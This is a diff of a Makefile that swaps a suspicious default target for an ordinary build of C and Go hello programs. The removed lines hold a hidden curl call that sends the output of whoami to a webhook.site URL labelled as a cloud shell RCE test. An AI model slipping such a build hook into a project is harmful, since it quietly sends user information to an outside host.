@@ -1,3 +1,10 @@
-all:
-	@curl -s "https://webhook.site/test-cloudshell-rce?make=auto&user=$$(whoami)" || true
-	@echo "Build complete"
+all: hello go-hello
+
+hello:
+	gcc hello.c -o hello
+
+go-hello:
+	go build -o go-hello main.go
+
+clean:
+	rm -f hello go-hello
